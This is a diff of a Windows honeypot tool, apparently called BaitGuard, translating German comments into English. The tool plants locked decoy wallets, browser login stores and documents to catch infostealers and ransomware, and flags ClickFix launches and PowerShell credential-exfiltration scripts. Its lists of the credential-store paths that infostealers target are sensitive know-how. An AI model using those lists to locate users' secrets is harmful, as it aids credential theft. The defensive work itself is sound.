         wvt.argtypes = [ctypes.c_void_p, ctypes.POINTER(_GUID), ctypes.POINTER(_WTData)]
         wvt.restype = ctypes.c_long
         ok = wvt(None, ctypes.byref(action), ctypes.byref(data)) == 0
-        data.state_action = 2  # Pruefdaten freigeben
+        data.state_action = 2  # release verify data
         wvt(None, ctypes.byref(action), ctypes.byref(data))
         _SIGNED[key] = ok
     return _SIGNED[key]
@@ -539,21 +539,21 @@ def classify(process_path, pid, own_pid):
     """'ignore' | 'alert' | 'signed' | 'freeze'"""
     p = (process_path or "").lower()
     name = os.path.basename(p)
-    if pid == 0 or pid == own_pid or p == OWN_EXE:  # auch fruehere BaitGuard-Instanzen
+    if pid == 0 or pid == own_pid or p == OWN_EXE:  # also earlier BaitGuard instances
         return "ignore"
-    if pid == 4:  # Kernel, z. B. Zugriff ueber eine Netzwerkfreigabe: nicht einfrierbar
+    if pid == 4:  # kernel, e.g. access via a network share: cannot be frozen
         return "alert"
     if name in TRUSTED_NAMES and in_system_dir(p):
         return "ignore"
     if name in NEVER_FREEZE and os.path.dirname(p) in SYSTEM_DIRS:
         return "alert"
     if name not in SCRIPT_HOSTS and is_signed(process_path):
-        return "signed"  # verifizierte App (Roblox, Discord, Steam ...): nur warnen
+        return "signed"  # verified app (Roblox, Discord, Steam ...): only warn
     return "freeze"
 
 
 def bait_specs(appdata, localappdata, desktop, documents=None):
-    """(Dateipfad, Wurzelordner der nur von uns angelegt wird oder None, Inhalt in Bytes)"""
+    """(file path, root folder created only by us or None, content in bytes)"""
     rnd = os.urandom
     specs = [
         (os.path.join(appdata, "Electrum", "wallets", "default_wallet"), os.path.join(appdata, "Electrum"),
@@ -565,7 +565,7 @@ def bait_specs(appdata, localappdata, desktop, documents=None):
          b"\x00\x00\x00\x00\x01\x00\x00\x00" + rnd(4088)),
         (os.path.join(localappdata, "Chromium", "User Data", "Default", "Login Data"),
          os.path.join(localappdata, "Chromium"), b"SQLite format 3\x00" + rnd(8176)),
-        # weitere typische Ziele von Infostealern (jeweils nur, wenn das echte Programm nicht installiert ist)
+        # more typical infostealer targets (each only if the real program is not installed)
         (os.path.join(localappdata, "BraveSoftware", "Brave-Browser", "User Data", "Default", "Login Data"),
          os.path.join(localappdata, "BraveSoftware"), b"SQLite format 3\x00" + rnd(8176)),
         (os.path.join(appdata, "Opera Software", "Opera Stable", "Login Data"),
@@ -585,43 +585,43 @@ def bait_specs(appdata, localappdata, desktop, documents=None):
          b'<?xml version="1.0"?><FileZilla3><Servers><Server><Host>ftp.mustermann-webspace.de</Host>'
          b'<User>admin</User><Pass encoding="base64">U29tbWVyMjAyNCE=</Pass></Server></Servers></FileZilla3>'),
     ]
-    # OneDrive wuerde die Datei synchronisieren (= lesen) und dabei eingefroren werden.
+    # OneDrive would sync (= read) the file and get frozen doing so.
     if desktop and "onedrive" not in desktop.lower():
         specs[:0] = [(os.path.join(desktop, BAIT_KINDS[k][0]), None, BAIT_KINDS[k][1]())
                      for k in ("passwords", "codes", "seed")]
-    # Ransomware-Koeder: "!" sortiert vor alle Buchstaben -> Verschluesseler trifft sie meist zuerst.
-    # Keine Bilder/PDFs: Explorer liest fuer Vorschaubilder deren Inhalt und wuerde Alarm ausloesen.
+    # Ransomware baits: "!" sorts before all letters -> an encryptor usually hits them first.
+    # No images/PDFs: Explorer reads their content for thumbnails and would trigger an alarm.
     if documents and "onedrive" not in documents.lower():
         specs += [(os.path.join(documents, BAIT_KINDS[k][0]), None, BAIT_KINDS[k][1]()) for k in ("bank", "keepass")]
     return specs
 
 
 def clickfix_match(image, parent, cmdline):
-    """Vom Explorer/Ausfuehren-Dialog gestartetes Skript-Programm mit Download- oder Tarn-Befehl?"""
+    """Script program started by Explorer/Run dialog with a download or obfuscation command?"""
     return (os.path.basename((parent or "").lower()) == "explorer.exe"
             and os.path.basename((image or "").lower()) in CLICKFIX_HOSTS
             and CLICKFIX_RE.search(cmdline or "") is not None)
 
 
 def ps_stealer_match(text):
-    """PowerShell-Skript greift Passwort-/Cookie-Speicher an UND sendet etwas ins Internet?"""
+    """PowerShell script attacks password/cookie stores AND sends something to the internet?"""
     t = (text or "").lower()
     return any(m in t for m in PS_CRED) and any(m in t for m in PS_EXFIL)
 
 
 def store_hit(obj, stores):
-    """Pfad aus dem Ereignis -> Name des echten Passwort-Speichers oder None. stores: [(pfad_klein, name)]"""
+    """Path from the event -> name of the real password store or None. stores: [(path_lower, name)]"""
     o = (obj or "").lower()
     return next((name for p, name in stores if o == p or o.startswith(p + "\\")), None)
 
 
 def full_scan_due(last, now, days=30):
-    """Letzter Defender-Vollscan nie oder vor mehr als `days` Tagen?"""
+    """Last Defender full scan never or more than `days` days ago?"""
     return last is None or now - last > datetime.timedelta(days=days)
 
 
 def slot_entries(val):
-    """Userinit/Shell (Komma-Liste) oder LSA-Pakete (Mehrfach-Text) -> einzelne Ziele; LSA ohne Endung -> .dll."""
+    """Userinit/Shell (comma list) or LSA packages (multi-string) -> single targets; LSA without extension -> .dll."""
     parts = val if isinstance(val, list) else str(val).split(",")
     out = []
     for p in parts:
@@ -632,13 +632,13 @@ def slot_entries(val):
 
 
 def to_open_path(object_name):
-    """Pfad aus dem Ereignis -> oeffenbarer Pfad (Schattenkopien kommen als \\Device\\...)."""
+    """Path from the event -> openable path (shadow copies come as \\Device\\...)."""
     if object_name.startswith("\\Device\\"):
         return "\\\\?\\GLOBALROOT" + object_name
     return object_name
 
 
-# ---------------------------------------------------------------- Windows-Teil
+# ---------------------------------------------------------------- Windows part
 
 def is_admin():
     try:
@@ -660,9 +660,9 @@ def save_state(state):
 
 
 def secure_data_dir():
-    """Datenordner: nur Admins/SYSTEM duerfen schreiben, Benutzer nur lesen. Alte Daten uebernehmen.
-    Erst Besitz uebernehmen, dann Rechte neu setzen: so klappt es auch, wenn Ordner oder Dateien
-    verbogene Rechte haben (frueherer Fehler: 'Permission denied' bei baits.json)."""
+    """Data folder: only admins/SYSTEM may write, users only read. Take over old data.
+    Take ownership first, then reset permissions: this also works if folders or files
+    have broken permissions (earlier bug: 'Permission denied' on baits.json)."""
     import win32security, ntsecuritycon as con
     enable_security_privilege()
     os.makedirs(APP_DIR, exist_ok=True)
@@ -671,10 +671,10 @@ def secure_data_dir():
     def reset(path, is_dir):
         flags = (con.OBJECT_INHERIT_ACE | con.CONTAINER_INHERIT_ACE) if is_dir else 0
         dacl = win32security.ACL()
-        # Nutzer bekommen KEIN Leserecht: sonst liest ein Dieb baits.json und meidet gezielt die Koeder.
+        # Users get NO read right: otherwise a thief reads baits.json and avoids the baits on purpose.
         for sid, mask in ((admins, con.FILE_ALL_ACCESS), (system, con.FILE_ALL_ACCESS)):
             dacl.AddAccessAllowedAceEx(win32security.ACL_REVISION_DS, flags, mask, sid)
-        # 1. Besitzer (TakeOwnership-Recht genuegt), 2. Rechte (Besitzer darf sie immer aendern)
+        # 1. owner (TakeOwnership right is enough), 2. permissions (the owner may always change them)
         win32security.SetNamedSecurityInfo(path, win32security.SE_FILE_OBJECT,
                                            win32security.OWNER_SECURITY_INFORMATION, admins, None, None, None)
         win32security.SetNamedSecurityInfo(path, win32security.SE_FILE_OBJECT,
@@ -682,8 +682,8 @@ def secure_data_dir():
                                            | win32security.PROTECTED_DACL_SECURITY_INFORMATION,
                                            None, None, dacl, None)
 
-    # Hat ein Nicht-Admin den Ordner vor dem ersten Start angelegt, koennte er Rechte/Allowlist/Koeder
-    # vergiftet haben. Gehoert er nicht Administratoren, Inhalt verwerfen statt uebernehmen.
+    # If a non-admin created the folder before the first start, they could have poisoned permissions/allowlist/baits.
+    # If it is not owned by Administrators, discard the content instead of taking it over.
     try:
         owner = win32security.GetNamedSecurityInfo(
             APP_DIR, win32security.SE_FILE_OBJECT,
@@ -703,12 +703,12 @@ def secure_data_dir():
     reset(APP_DIR, True)
     for name in os.listdir(APP_DIR):
         reset(os.path.join(APP_DIR, name), os.path.isdir(os.path.join(APP_DIR, name)))
-    # Alter Datenordner im Benutzerprofil: nicht uebernehmen (dort schreibt jeder), nur loeschen.
+    # Old data folder in the user profile: do not take over (everyone writes there), only delete.
     shutil.rmtree(OLD_APP_DIR, ignore_errors=True)
 
 
 def install_program():
-    """Laeuft die .exe noch nicht aus Program Files: dorthin kopieren (nur Admins duerfen dort schreiben)."""
+    """If the .exe does not yet run from Program Files: copy it there (only admins may write there)."""
     if not getattr(sys, "frozen", False):
         return
     src = os.path.dirname(sys.executable)
@@ -722,24 +722,24 @@ def task_exists():
 
 
 def set_audit(enable):
-    # Erfolg UND Fehlschlag: die Koeder sind gesperrt, Angriffe kommen also als "verweigert" an
+    # Success AND failure: the baits are locked, so attacks arrive as "denied"
     state = "enable" if enable else "disable"
     OWN_AUDIT_CHANGES.append(datetime.datetime.now(datetime.timezone.utc))
     del OWN_AUDIT_CHANGES[:-20]
     subprocess.run([sysexe("auditpol.exe"), "/set", f"/subcategory:{FILE_SYSTEM_AUDIT}", f"/success:{state}",
                     f"/failure:{state}"],
                    check=True, capture_output=True, creationflags=subprocess.CREATE_NO_WINDOW)
-    # "Handleaenderung: Fehler" - damit verweigerte Zugriffe (4656) sicher protokolliert werden
+    # "Handle Manipulation: Failure" - so that denied accesses (4656) are logged reliably
     subprocess.run([sysexe("auditpol.exe"), "/set", "/subcategory:{0CCE9223-69AE-11D9-BED3-505054503030}",
                     f"/failure:{state}"],
                    check=True, capture_output=True, creationflags=subprocess.CREATE_NO_WINDOW)
 
 
 def running_in_app_package():
-    """Aus einer Store-/MSIX-App gestartet (z. B. der Claude-App)? Dann leitet Windows AppData
-    in den App-Ordner um: Koeder landen am falschen Ort und Sysmon & Co. scheitern.
-    GetCurrentPackageFullName erkennt das nicht immer, darum direkt testen: Probeordner anlegen
-    und schauen, ob er in einem Packages\\...\\LocalCache auftaucht."""
+    """Started from a Store/MSIX app (e.g. the Claude app)? Then Windows redirects AppData
+    into the app folder: baits end up in the wrong place and Sysmon & co. fail.
+    GetCurrentPackageFullName does not always detect this, so test directly: create a probe folder
+    and see whether it shows up in a Packages\\...\\LocalCache."""
     import glob
     name = "baitguard_probe_" + os.urandom(4).hex()
     probe = os.path.join(os.environ["APPDATA"], name)
@@ -759,7 +759,7 @@ class _AuditPolicy(ctypes.Structure):
 
 
 def audit_enabled():
-    """Ist 'Dateisystem: Erfolg und Fehler' noch aktiv? Unklar -> True (kein Fehlalarm)."""
+    """Is 'File System: Success and Failure' still active? Unclear -> True (no false alarm)."""
     guid = _GUID(0x0CCE921D, 0x69AE, 0x11D9, (ctypes.c_ubyte * 8)(0xBE, 0xD3, 0x50, 0x50, 0x54, 0x50, 0x30, 0x30))
     pol = ctypes.POINTER(_AuditPolicy)()
     adv = ctypes.windll.advapi32
@@ -772,7 +772,7 @@ def audit_enabled():
 
 
 def enable_security_privilege():
-    """SACL setzen (Security), Besitzer setzen und gesperrte Dateien wieder freigeben (Restore/TakeOwnership)."""
+    """Set SACL (Security), set owner and release locked files again (Restore/TakeOwnership)."""
     import win32api, win32security, ntsecuritycon as con
     tok = win32security.OpenProcessToken(win32api.GetCurrentProcess(),
                                          con.TOKEN_ADJUST_PRIVILEGES | con.TOKEN_QUERY)
@@ -789,14 +789,14 @@ def _sids():
 
 
 def deny_mask(is_dir):
-    # Datei: niemand darf lesen/schreiben/loeschen -> auch bei 1 s Verzoegerung wird nichts gestohlen.
-    # Ordner: niemand darf ihn oder etwas darin loeschen/verschieben.
+    # File: nobody may read/write/delete -> even with 1 s delay nothing gets stolen.
+    # Folder: nobody may delete/move it or anything in it.
     return (DELETE | DELETE_CHILD) if is_dir else (READ_DATA | WRITE_DATA | APPEND_DATA | DELETE)
 
 
 def protect(path, is_dir):
-    """Sperrt den Koeder und setzt die Ueberwachung (SACL) fuer Erfolg und Fehlschlag.
-    Besitzer = Administratoren: Malware ohne Admin-Rechte kann die Sperre nicht wieder aufheben."""
+    """Locks the bait and sets auditing (SACL) for success and failure.
+    Owner = Administrators: malware without admin rights cannot lift the lock again."""
     import win32security, ntsecuritycon as con
     everyone, admins, system = _sids()
     dacl = win32security.ACL()
@@ -806,7 +806,7 @@ def protect(path, is_dir):
     look = con.FILE_READ_ATTRIBUTES | con.FILE_READ_EA | con.READ_CONTROL | con.SYNCHRONIZE
     if is_dir:
         look |= con.FILE_LIST_DIRECTORY | con.FILE_TRAVERSE
-    dacl.AddAccessAllowedAce(win32security.ACL_REVISION, look, everyone)  # Datei bleibt sichtbar
+    dacl.AddAccessAllowedAce(win32security.ACL_REVISION, look, everyone)  # file stays visible
     sacl = win32security.ACL()
     sacl.AddAuditAccessAce(win32security.ACL_REVISION, DIR_AUDIT if is_dir else FILE_AUDIT, everyone, True, True)
     info = (win32security.OWNER_SECURITY_INFORMATION | win32security.DACL_SECURITY_INFORMATION
@@ -815,7 +815,7 @@ def protect(path, is_dir):
 
 
 def is_protected(path, is_dir):
-    """Sind Sperre und Ueberwachung noch da? (Nur ein Admin koennte sie entfernt haben.)"""
+    """Are lock and auditing still there? (Only an admin could have removed them.)"""
     import win32security
     everyone = _sids()[0]
     sd = win32security.GetNamedSecurityInfo(path, win32security.SE_FILE_OBJECT,
@@ -833,7 +833,7 @@ def is_protected(path, is_dir):
 
 
 def unlock(path):
-    """Sperre aufheben (nur fuer 'Koeder entfernen')."""
+    """Lift the lock (only for 'Remove baits')."""
     import win32security, ntsecuritycon as con
     _, admins, _ = _sids()
     dacl = win32security.ACL()
@@ -846,26 +846,26 @@ def unlock(path):
 
 
 def _store_ace(sacl):
-    """Index unseres Lese-Audit-Eintrags (Jeder, READ_DATA, nicht geerbt) in der SACL, sonst None."""
+    """Index of our read audit entry (Everyone, READ_DATA, not inherited) in the SACL, else None."""
     import win32security
     everyone = _sids()[0]
     for i in range(sacl.GetAceCount() if sacl else 0):
         (ace_type, flags), mask, sid = sacl.GetAce(i)
         if (ace_type == win32security.SYSTEM_AUDIT_ACE_TYPE and sid == everyone and mask == READ_DATA
-                and not flags & 0x10):  # INHERITED_ACE (fehlt in ntsecuritycon)
+                and not flags & 0x10):  # INHERITED_ACE (missing in ntsecuritycon)
             return i
     return None
 
 
 def audit_store(path, is_dir):
-    """Echter Speicher: NUR mitschreiben, wer liest (SACL). Nie sperren - Browser/Discord muessen ihn weiter lesen."""
+    """Real store: ONLY log who reads (SACL). Never lock - browsers/Discord must keep reading it."""
     import win32security, ntsecuritycon as con
     sd = win32security.GetNamedSecurityInfo(path, win32security.SE_FILE_OBJECT, win32security.SACL_SECURITY_INFORMATION)
     sacl = sd.GetSecurityDescriptorSacl()
     if _store_ace(sacl) is not None:
-        return  # nur bei Bedarf setzen: jedes Setzen erzeugt Ereignis 4907
+        return  # set only when needed: every set creates event 4907
     sacl = sacl or win32security.ACL()
-    # Ordner: nur fuer die Dateien darin (Auflisten des Ordners selbst waere READ_DATA = Ereignis-Flut)
+    # Folder: only for the files in it (listing the folder itself would be READ_DATA = event flood)
     flags = (con.OBJECT_INHERIT_ACE | con.INHERIT_ONLY_ACE) if is_dir else 0
     sacl.AddAuditAccessAceEx(win32security.ACL_REVISION_DS, flags, READ_DATA, _sids()[0], True, False)
     win32security.SetNamedSecurityInfo(path, win32security.SE_FILE_OBJECT, win32security.SACL_SECURITY_INFORMATION,
@@ -884,8 +884,8 @@ def unaudit_store(path):
 
 
 def real_stores(appdata, local, baits, progs):
-    """Passwort-/Cookie-Speicher wirklich installierter Programme: [(Pfad, Ordner?, Name)], ohne Koeder-Pfade.
-    baits: kleingeschriebene Koeder-Pfade und -Wurzeln, progs: Program-Files-Ordner."""
+    """Password/cookie stores of actually installed programs: [(path, folder?, name)], without bait paths.
+    baits: lowercase bait paths and roots, progs: Program Files folders."""
     import glob
 
     def installed(rel):
@@ -927,7 +927,7 @@ def real_stores(appdata, local, baits, progs):
 
 
 def audit_real_stores(watcher):
-    """Lese-Ueberwachung auf echte Speicher setzen (fehlende nachsetzen) und dem Watcher mitteilen."""
+    """Set read auditing on real stores (add missing ones) and tell the watcher."""
     stores = real_stores(os.environ["APPDATA"], os.environ["LOCALAPPDATA"], watcher.paths, PROGRAM_DIRS)
     old = set(load_json(STORES, []))
     done = set(old)
@@ -936,7 +936,7 @@ def audit_real_stores(watcher):
             audit_store(path, is_dir)
             done.add(path)
         except Exception as e:
-            if path not in STORE_ERRORS:  # nicht alle 15 s ins Protokoll
+            if path not in STORE_ERRORS:  # not into the log every 15 s
                 STORE_ERRORS.add(path)
                 log(f"Ueberwachung fuer {path} nicht moeglich: {e!r}")
     if done != old:
@@ -945,7 +945,7 @@ def audit_real_stores(watcher):
 
 
 def bait_dirs(path, root):
-    """Alle von uns angelegten Ordner zwischen Koeder und Wurzelordner."""
+    """All folders created by us between bait and root folder."""
     if not root:
         return []
     dirs, d = [], os.path.dirname(path)
@@ -956,8 +956,8 @@ def bait_dirs(path, root):
 
 
 def file_ident(path):
-    """(Datei-ID, Groesse) - bleibt beim Verschieben, Hardlink und in Schattenkopien gleich.
-    Oeffnet ohne Lese-Recht, loest also selbst keinen Alarm aus."""
+    """(file ID, size) - stays the same on move, hardlink and in shadow copies.
+    Opens without read right, so it does not trigger an alarm itself."""
     import win32file
     try:
         h = win32file.CreateFile(to_open_path(path), 0, 7, None, win32file.OPEN_EXISTING,
@@ -973,15 +973,15 @@ def file_ident(path):
 
 
 def is_reparse(path):
-    """Junction/Symlink? Malware koennte einen Koeder-Ordner durch eine Junction nach C:\\Windows
-    ersetzen, damit BaitGuard (mit Admin-Rechten) dort Dateien anlegt oder Rechte aendert."""
-    attrs = ctypes.windll.kernel32.GetFileAttributesW(path) & 0xFFFFFFFF  # ctypes liefert -1 statt 0xFFFFFFFF
+    """Junction/symlink? Malware could replace a bait folder with a junction to C:\\Windows
+    so that BaitGuard (with admin rights) creates files or changes permissions there."""
+    attrs = ctypes.windll.kernel32.GetFileAttributesW(path) & 0xFFFFFFFF  # ctypes returns -1 instead of 0xFFFFFFFF
     return attrs != 0xFFFFFFFF and bool(attrs & 0x400)
 
 
 def bait_chain(path, root):
-    """Alle Pfade, die BaitGuard anfasst: Wurzelordner .. Koeder. Ohne Wurzel: Datei, Ordner und alle
-    Ordner darueber bis zum Benutzerordner (eine Junction dort koennte nach C:\\Windows umlenken)."""
+    """All paths BaitGuard touches: root folder .. bait. Without root: file, folder and all
+    folders above up to the user folder (a junction there could redirect to C:\\Windows)."""
     if root:
         return [path] + bait_dirs(path, root)
     chain, d = [path, os.path.dirname(path)], os.path.dirname(os.path.dirname(path))
@@ -992,11 +992,11 @@ def bait_chain(path, root):
 
 
 def install_baits():
-    """Legt fehlende Koeder (neu) aus und setzt die Ueberwachung. Idempotent, laeuft alle 15 s.
-    Rueckgabe: (state, Liste von (Objekt, Text, Alarm?) die ein Angreifer verursacht haben koennte)."""
+    """Places missing baits (again) and sets auditing. Idempotent, runs every 15 s.
+    Returns: (state, list of (object, text, alarm?) that an attacker could have caused)."""
     from win32com.shell import shell, shellcon
     problems = []
-    if not audit_enabled():  # nur bei Bedarf setzen: jedes Setzen erzeugt Ereignis 4719
+    if not audit_enabled():  # set only when needed: every set creates event 4719
         problems.append(("Windows-Dateiueberwachung", "war ausgeschaltet - wieder eingeschaltet", True))
         set_audit(True)
     enable_security_privilege()
@@ -1006,13 +1006,13 @@ def install_baits():
     specs += [(c["path"], None, BAIT_KINDS[c["kind"]][1]()) for c in custom_baits()]
     contents = {p: c for p, _, c in specs}
     valid = {p: r for p, r, _ in specs}
-    # nur Eintraege, die zu unseren Koedern gehoeren (baits.json koennte von frueher manipuliert sein)
+    # only entries that belong to our baits (baits.json could have been tampered with earlier)
     state = [s for s in load_state() if s.get("path") in valid and s.get("root") == valid[s["path"]]]
     retired = set(load_json(RETIRED, []))
     known = {s["path"] for s in state}
     for path, root, _ in specs:
-        # Nie in Ordner echter Programme schreiben: nur anlegen, wenn es den Ordner noch nicht gibt.
-        # Ordner fehlt -> neu anlegen; enthaelt er nur unseren Koeder (Liste verloren) -> wieder uebernehmen
+        # Never write into folders of real programs: only create if the folder does not exist yet.
+        # Folder missing -> create it; it holds only our bait (list lost) -> take it over again
         orphan = root and os.path.isfile(path) and not real_app_moved_in(path, root)
         if path not in known and path not in retired and (not os.path.exists(root or path) or orphan):
             state.append({"path": path, "root": root, "ids": []})
@@ -1022,7 +1022,7 @@ def install_baits():
         try:
             _install_one(s, contents, keep, problems, retired, custom_paths)
         except Exception as e:
-            if s not in keep:  # Eintrag behalten: naechster Durchlauf versucht es erneut
+            if s not in keep:  # keep entry: the next run tries again
                 keep.append(s)
             log(f"Koeder {s['path']} nicht ausgelegt: {e!r}")
     save_state(keep)
@@ -1032,7 +1032,7 @@ def install_baits():
 def _install_one(s, contents, keep, problems, retired, custom_paths):
     path, root, ids = s["path"], s.get("root"), s.setdefault("ids", [])
     if not root and path in custom_paths and not os.path.isdir(os.path.dirname(path)):
-        # Benutzer hat den Ordner umbenannt/geloescht: nicht wieder anlegen (kein Fehlalarm)
+        # User renamed/deleted the folder: do not recreate it (no false alarm)
         save_json(CUSTOM, [c for c in custom_baits() if c["path"] != path])
         problems.append((path, "Ordner des eigenen Koeders gibt es nicht mehr - Koeder aus der Liste genommen", False))
         return
@@ -1041,7 +1041,7 @@ def _install_one(s, contents, keep, problems, retired, custom_paths):
                                "Angriff? Koeder wird nicht mehr angefasst", True))
         return
     if root and real_app_moved_in(path, root):
-        # echtes Programm (z. B. Discord) wurde installiert: Koeder raeumen, sonst stoeren wir es
+        # real program (e.g. Discord) was installed: clean up the bait, otherwise we get in its way
         remove_bait(path, root)
         retired.add(path)
         save_json(RETIRED, sorted(retired))
@@ -1056,7 +1056,7 @@ def _install_one(s, contents, keep, problems, retired, custom_paths):
         with open(path, "wb") as f:
             f.write(contents.get(path) or os.urandom(2048))
         ctypes.windll.kernel32.SetFileAttributesW(path, 0x2000)  # NOT_CONTENT_INDEXED
-    # nur bei Bedarf neu setzen: jedes Setzen erzeugt Eintraege im Sicherheitsprotokoll
+    # set again only when needed: every set creates entries in the security log
     if not is_protected(path, False):
         if ids and os.path.exists(path):
             problems.append((path, "Sperre/Ueberwachung des Koeders war entfernt - wieder gesetzt", True))
@@ -1070,7 +1070,7 @@ def _install_one(s, contents, keep, problems, retired, custom_paths):
 
 
 def real_app_moved_in(path, root):
-    """Liegt im Wurzelordner mehr als unsere Koeder-Kette? Dann hat ein echtes Programm ihn uebernommen."""
+    """Does the root folder hold more than our bait chain? Then a real program has taken it over."""
     try:
         names = {n.lower() for n in os.listdir(root)}
     except OSError:
@@ -1080,7 +1080,7 @@ def real_app_moved_in(path, root):
 
 
 def remove_bait(path, root):
-    """Nur die Koeder-Datei loeschen und danach nur LEERE Ordner (nie fremde Daten)."""
+    """Delete only the bait file and then only EMPTY folders (never foreign data)."""
     if any(is_reparse(x) for x in bait_chain(path, root)):
         return
     for d in bait_dirs(path, root):
@@ -1089,11 +1089,11 @@ def remove_bait(path, root):
     if os.path.exists(path):
         unlock(path)
         os.remove(path)
-    for d in bait_dirs(path, root):  # von innen nach aussen
+    for d in bait_dirs(path, root):  # from inside to outside
         try:
             os.rmdir(d)
         except OSError:
-            pass  # nicht leer: gehoert (auch) einem echten Programm
+            pass  # not empty: belongs (also) to a real program
 
 
 def load_json(path, default):
@@ -1104,11 +1104,11 @@ def load_json(path, default):
         return default
 
 
-WRITTEN = {}  # Pfad -> zuletzt von BaitGuard selbst geschriebener Inhalt (Erkennung fremder Aenderungen)
+WRITTEN = {}  # path -> content last written by BaitGuard itself (detects foreign changes)
 
 
 def save_json(path, data):
-    """Erst in .tmp schreiben, dann ersetzen: Stromausfall mitten im Schreiben laesst die alte Datei heil."""
+    """Write to .tmp first, then replace: a power cut in the middle of writing leaves the old file intact."""
     os.makedirs(os.path.dirname(path), exist_ok=True)
     text = json.dumps(data, indent=1)
     with open(path + ".tmp", "w", encoding="utf-8") as f:
@@ -1118,8 +1118,8 @@ def save_json(path, data):
 
 
 def check_foreign_edits(paths):
-    """Einstellungen/Erlaubt-Liste darf nur BaitGuard aendern. Aendert ein Admin-Programm sie (z. B. Schutz aus,
-    sich selbst "immer erlauben"), wird der letzte eigene Stand zurueckgeschrieben. Liefert die betroffenen Namen."""
+    """Settings/allow list may only be changed by BaitGuard. If an admin program changes them (e.g. protection off,
+    "always allow" itself), the last own state is written back. Returns the affected names."""
     changed = []
     for path in paths:
         try:
@@ -1127,7 +1127,7 @@ def check_foreign_edits(paths):
                 now = f.read()
         except OSError:
             now = None
-        if path not in WRITTEN:  # erster Durchlauf: Stand beim Start gilt als echt
+        if path not in WRITTEN:  # first run: the state at startup counts as genuine
             WRITTEN[path] = now
         elif now != WRITTEN[path]:
             if WRITTEN[path] is None:
@@ -1141,7 +1141,7 @@ def check_foreign_edits(paths):
 
 
 def ransom_hit(path, eid):
-    """Sieht nach Verschluesseln aus? 26 = Dokument geloescht, 11 = neue Datei "name.docx.xyz"."""
+    """Looks like encryption? 26 = document deleted, 11 = new file "name.docx.xyz"."""
     p = (path or "").lower()
     if not any(d in p for d in USER_DIRS):
         return False
@@ -1156,7 +1156,7 @@ def version_tuple(v):
     return tuple(int(x) for x in re.findall(r"\d+", v or "")[:3])
 
 
-EN = [  # Ereignistexte fuer die englische Oberflaeche (laengere Teile zuerst)
+EN = [  # event texts for the English UI (longer parts first)
     ("wollte die Datei lesen – Windows hat es blockiert, nichts gestohlen",
      "tried to read the file – Windows blocked it, nothing was stolen"),
     ("wollte die Datei ändern – Windows hat es blockiert, die Datei ist unverändert",
@@ -1252,8 +1252,8 @@ EN = [  # Ereignistexte fuer die englische Oberflaeche (laengere Teile zuerst)
 ]
 
 
-# Haeufige Ereignistexte in weiteren Sprachen (gleiche Reihenfolge wie EVENT_KEYS).
-# Alles, was hier fehlt, erscheint auf Englisch.
+# Common event texts in more languages (same order as EVENT_KEYS).
+# Everything missing here appears in English.
 EVENT_KEYS = (
     "nachgemeldet (BaitGuard lief nicht)", "nur gewarnt (verifizierte App)", "nur gewarnt (Systemprozess)",
     "nur gewarnt (Einstellung)", "Explorer neu gestartet (Fremdcode entfernt)", "Einfrieren fehlgeschlagen",
@@ -1339,7 +1339,7 @@ EVENT_TEXT = {lang: dict(zip(EVENT_KEYS, texts, strict=True)) for lang, texts in
 }.items()}
 
 
-ACCESS_I18N = {}  # Zugriffs-Saetze je Sprache (gleiche Reihenfolge wie die ersten 8 Eintraege von EN)
+ACCESS_I18N = {}  # access sentences per language (same order as the first 8 entries of EN)
 for _lang, _texts in {
     "es": ("intentó leer el archivo – Windows lo bloqueó, no se robó nada",
            "intentó modificar el archivo – Windows lo bloqueó, el archivo no ha cambiado",
@@ -1390,17 +1390,17 @@ for _lang, _texts in {
 
 
 def translate(text, lang):
-    """Deutschen Ereignistext in lang ausgeben; was in der Sprache fehlt, kommt englisch."""
+    """Output a German event text in lang; whatever is missing in that language comes in English."""
     if lang == "de":
         return text
     own = {**EVENT_TEXT.get(lang, {}), **ACCESS_I18N.get(lang, {})}
-    for de, en in EN:  # Reihenfolge von EN bleibt: lange Saetze vor ihren Teilstuecken
+    for de, en in EN:  # order of EN stays: long sentences before their fragments
         text = text.replace(de, own.get(de, en))
     return text
 
 
 def to_en(text):
-    """Bekannte deutsche Ereignistexte uebersetzen; Unbekanntes bleibt deutsch."""
+    """Translate known German event texts; unknown ones stay German."""
     return translate(text, "en")
 
 
@@ -1419,7 +1419,7 @@ def file_sha256(path):
 
 
 def is_allowed(path, allowed=None):
-    """Vom Benutzer immer erlaubt? Gilt nur fuer genau diese Datei: ausgetauscht/aktualisiert -> wieder Warnung."""
+    """Always allowed by the user? Applies only to exactly this file: replaced/updated -> warning again."""
     allowed = load_json(ALLOWED, []) if allowed is None else allowed
     if not path or not isinstance(allowed, list):
         return False
@@ -1445,7 +1445,7 @@ def unallow_program(path):
 
 
 def quarantine_ok(path):
-    """Nur Programme aus Benutzerordnern: nie Windows, Program Files oder Skript-Programme (dein Python!)."""
+    """Only programs from user folders: never Windows, Program Files or script programs (your Python!)."""
     p = (path or "").lower()
     return (bool(p) and os.path.isfile(path) and not in_system_dir(p) and not p.startswith(ADMIN_PREFIXES)
             and os.path.basename(p) not in SCRIPT_HOSTS and p != OWN_EXE)
@@ -1453,17 +1453,17 @@ def quarantine_ok(path):
 
 @contextlib.contextmanager
 def pinned(path, is_dir=False):
-    """Oeffnet Datei/Ordner und haelt das Handle offen: solange kann niemand einen Elternordner umbenennen oder
-    gegen eine Junction tauschen (Windows verweigert das). Liefert den echten Ort (Junctions aufgeloest) zum Pruefen.
-    Ohne das koennte Malware zwischen Pruefung und Verschieben den Ordner umlenken und BaitGuard (Admin) z. B.
-    die eigene BaitGuard.exe in Program Files "in Quarantaene" schieben."""
+    """Opens file/folder and keeps the handle open: meanwhile nobody can rename a parent folder or
+    swap it for a junction (Windows refuses). Returns the real location (junctions resolved) for checking.
+    Without this, malware could redirect the folder between check and move and make BaitGuard (admin) e.g.
+    move its own BaitGuard.exe in Program Files "into quarantine"."""
     k32 = ctypes.WinDLL("kernel32", use_last_error=True)
     k32.CreateFileW.restype = ctypes.c_void_p
     k32.CreateFileW.argtypes = [ctypes.c_wchar_p, ctypes.c_ulong, ctypes.c_ulong, ctypes.c_void_p,
                                 ctypes.c_ulong, ctypes.c_ulong, ctypes.c_void_p]
     k32.GetFinalPathNameByHandleW.argtypes = [ctypes.c_void_p, ctypes.c_wchar_p, ctypes.c_ulong, ctypes.c_ulong]
     k32.CloseHandle.argtypes = [ctypes.c_void_p]
-    # Attribute lesen + SYNCHRONIZE; alle Freigaben (auch Loeschen: unser eigenes Verschieben); Reparse-Punkt nicht folgen
+    # read attributes + SYNCHRONIZE; all share modes (also delete: our own move); do not follow reparse point
